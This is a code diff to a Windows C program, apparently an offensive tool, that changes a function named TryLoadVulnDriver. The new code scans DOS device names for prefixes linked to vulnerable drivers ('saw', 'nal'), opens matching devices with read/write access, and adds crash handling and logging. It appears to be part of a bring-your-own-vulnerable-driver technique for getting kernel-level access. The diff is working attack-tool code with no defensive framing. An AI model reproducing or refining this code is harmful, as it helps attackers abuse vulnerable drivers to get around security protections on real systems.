@@ -1404,18 +1404,28 @@ static BOOL TryLoadVulnDriver(LPCWSTR basePath, LPCWSTR fileName,
             WCHAR *devBuf = (WCHAR*)VirtualAlloc(NULL, 512*1024, MEM_COMMIT, PAGE_READWRITE);
             DWORD len = devBuf ? QueryDosDeviceW(NULL, devBuf, 256*1024) : 0;
             if (len) {
-                LogInfo(L"TryLoad(%s): scanning DOS devices for driver match...", svcName);
-                for (WCHAR *p=devBuf; *p; p+=wcslen(p)+1) {
-                    if (_wcsnicmp(p, L"saw", 3)==0 || _wcsnicmp(p, L"nal", 3)==0 ||
-                        _wcsnicmp(p, L"intel", 5)==0) {
-                        WCHAR tryDev[128]; swprintf_s(tryDev,128,L"\\\\.\\%s",p);
-                        h = CreateFileW(tryDev,GENERIC_READ|GENERIC_WRITE,0,NULL,OPEN_EXISTING,0,NULL);
-                        if (h != INVALID_HANDLE_VALUE) {
-                            LogOk(L"TryLoad(%s): found device '%s' via scan!", svcName, tryDev);
-                            break;
+                LogInfo(L"TryLoad(%s): scanning %lu DOS device entries...", svcName, len);
+                int matches = 0;
+                __try {
+                    for (WCHAR *p=devBuf; *p && (p < devBuf+len); p+=wcslen(p)+1) {
+                        size_t nameLen = wcslen(p);
+                        if (nameLen < 3 || nameLen > 100) continue;
+                        if (_wcsnicmp(p, L"saw", 3)==0 || _wcsnicmp(p, L"nal", 3)==0) {
+                            WCHAR tryDev[128];
+                            _snwprintf(tryDev, 127, L"\\\\.\\%s", p); tryDev[127]=L'\0';
+                            LogInfo(L"  trying '%s'...", tryDev);
+                            matches++;
+                            h = CreateFileW(tryDev,GENERIC_READ|GENERIC_WRITE,0,NULL,OPEN_EXISTING,0,NULL);
+                            if (h != INVALID_HANDLE_VALUE) {
+                                LogOk(L"TryLoad(%s): found device '%s' via scan!", svcName, tryDev);
+                                break;
+                            }
                         }
                     }
+                } __except(EXCEPTION_EXECUTE_HANDLER) {
+                    LogFail(L"TryLoad(%s): device scan crashed (0x%08X)", svcName, GetExceptionCode());
                 }
+                if (h==INVALID_HANDLE_VALUE) LogInfo(L"TryLoad(%s): scan done, %d matches tried", svcName, matches);
             }
             if (devBuf) VirtualFree(devBuf, 0, MEM_RELEASE);
         }
